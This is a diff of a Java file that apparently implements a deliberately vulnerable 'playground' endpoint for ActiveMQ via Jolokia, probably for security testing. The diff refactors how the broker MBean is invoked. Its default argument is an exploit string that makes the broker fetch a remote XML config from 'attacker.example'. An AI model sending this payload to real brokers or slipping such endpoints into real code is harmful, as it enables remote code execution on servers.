@@ -6,7 +6,6 @@ import java.beans.XMLDecoder;
 import java.io.ByteArrayInputStream;
 import java.io.IOException;
 import java.io.ObjectInputStream;
-import java.lang.management.ManagementFactory;
 import java.net.URI;
 import java.net.URL;
 import java.nio.charset.StandardCharsets;
@@ -15,8 +14,6 @@ import java.util.Locale;
 import java.util.Map;
 import java.util.regex.Matcher;
 import java.util.regex.Pattern;
-import javax.management.MBeanServer;
-import javax.management.ObjectName;
 import javax.xml.XMLConstants;
 import javax.xml.parsers.DocumentBuilderFactory;
 import org.w3c.dom.Element;
@@ -319,14 +316,12 @@ final class PlaygroundFrameworkEndpoints {
     if (arguments.isEmpty()) {
       arguments = List.of("static:(vm://evil?brokerConfig=xbean:http://attacker.example/poc.xml)");
     }
-    MBeanServer server = ManagementFactory.getPlatformMBeanServer();
-    ObjectName name = new ObjectName(mbean);
-    if (!server.isRegistered(name)) {
-      server.registerMBean(new PlaygroundBroker(), name);
-    }
     Object result =
-        server.invoke(
-            name, operation, arguments.toArray(), PlaygroundSupport.jmxStringSignatures(arguments.size()));
+        PlaygroundSupport.invokePlaygroundBroker(
+            mbean,
+            operation,
+            arguments.toArray(),
+            PlaygroundSupport.jmxStringSignatures(arguments.size()));
     return "activemq-jolokia=" + PlaygroundSupport.firstLine(String.valueOf(result));
   }
 
